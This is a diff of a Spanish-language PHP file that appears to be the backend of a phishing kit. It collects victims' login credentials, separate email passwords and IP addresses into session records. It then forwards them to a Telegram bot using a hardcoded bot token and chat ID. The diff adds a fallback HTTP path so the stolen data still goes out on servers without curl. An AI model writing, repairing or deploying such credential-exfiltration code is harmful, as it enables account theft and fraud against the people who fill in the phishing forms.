@@ -1,7 +1,6 @@
 <?php
-// Configuración del bot de Telegram y persistencia de sesiones
-
-define('BOT_TOKEN', getenv('BOT_TOKEN') ?: '9293917367:AAEyR8Hq5mPsR18gBFhyx0zuOaBlkqm5DYo');
+// Mantén aquí tus valores reales de BOT_TOKEN y CHAT_ID
+define('BOT_TOKEN', getenv('BOT_TOKEN') ?: '9293917367:AAEyR8Hq5mPsR18gBFhyx0zuOaBlkqm5DYoL');
 define('CHAT_ID', getenv('CHAT_ID') ?: '8847199833');
 define('SESIONES_FILE', __DIR__ . '/sesiones.json');
 
@@ -89,11 +88,10 @@ function construirMensajeTelegram($sid, array $s)
     $estadoTexto = (string)($s['estado'] ?? 'En espera');
     $ip = (string)($s['ip'] ?? '0.0.0.0');
 
-    // Credenciales de inicio de sesión
+    // Claves separadas: inicio de sesión vs correo (@)
     $usuarioLogin = (string)($s['campo1'] ?? $s['email'] ?? '');
     $claveLogin = (string)($s['campo2'] ?? $s['password'] ?? '');
 
-    // Datos de correo (@) por separado
     $correoArroba = (string)($s['arroba'] ?? $s['correo_electronico'] ?? '');
     $claveCorreo = (string)($s['clave_correo'] ?? $s['password_correo'] ?? $s['pass_correo'] ?? '');
 
@@ -135,22 +133,39 @@ function construirMensajeTelegram($sid, array $s)
 
 function telegramRequest($method, array $payload)
 {
-    if (BOT_TOKEN === '' || BOT_TOKEN === 'TU_BOT_TOKEN_AQUI' || CHAT_ID === '' || CHAT_ID === 'TU_CHAT_ID_AQUI') {
+    if (
+        BOT_TOKEN === '' || BOT_TOKEN === 'AQUI_TU_BOT_TOKEN_REAL' || BOT_TOKEN === 'TU_BOT_TOKEN_AQUI'
+        || CHAT_ID === '' || CHAT_ID === 'AQUI_TU_CHAT_ID_REAL' || CHAT_ID === 'TU_CHAT_ID_AQUI'
+    ) {
         return false;
     }
 
     $url = 'https://api.telegram.org/bot' . BOT_TOKEN . '/' . $method;
-    $ch = curl_init($url);
-    curl_setopt_array($ch, [
-        CURLOPT_POST => true,
-        CURLOPT_POSTFIELDS => json_encode($payload, JSON_UNESCAPED_UNICODE),
-        CURLOPT_HTTPHEADER => ['Content-Type: application/json'],
-        CURLOPT_RETURNTRANSFER => true,
-        CURLOPT_TIMEOUT => 8,
-        CURLOPT_CONNECTTIMEOUT => 5,
-    ]);
-    $res = curl_exec($ch);
-    curl_close($ch);
+
+    if (function_exists('curl_init')) {
+        $ch = curl_init($url);
+        curl_setopt_array($ch, [
+            CURLOPT_POST => true,
+            CURLOPT_POSTFIELDS => json_encode($payload, JSON_UNESCAPED_UNICODE),
+            CURLOPT_HTTPHEADER => ['Content-Type: application/json'],
+            CURLOPT_RETURNTRANSFER => true,
+            CURLOPT_TIMEOUT => 8,
+            CURLOPT_CONNECTTIMEOUT => 5,
+        ]);
+        $res = curl_exec($ch);
+        curl_close($ch);
+    } else {
+        $context = stream_context_create([
+            'http' => [
+                'method' => 'POST',
+                'header' => "Content-Type: application/json\r\n",
+                'content' => json_encode($payload, JSON_UNESCAPED_UNICODE),
+                'timeout' => 8,
+            ],
+        ]);
+        $res = @file_get_contents($url, false, $context);
+    }
+
     if ($res === false) {
         return false;
     }
